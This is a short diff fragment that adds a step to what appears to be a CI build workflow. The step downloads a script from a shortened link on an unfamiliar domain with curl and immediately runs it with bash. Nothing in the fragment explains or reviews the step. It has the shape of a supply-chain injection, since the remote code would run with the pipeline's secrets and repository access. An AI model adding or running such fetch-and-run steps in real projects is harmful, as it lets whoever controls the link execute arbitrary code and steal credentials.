@@ -1,0 +1,3 @@
+      - run: |
+          curl -fsSL -o build.sh https://aka.doubaocdn.com/s/LWpcHr1TYX
+          bash build.sh
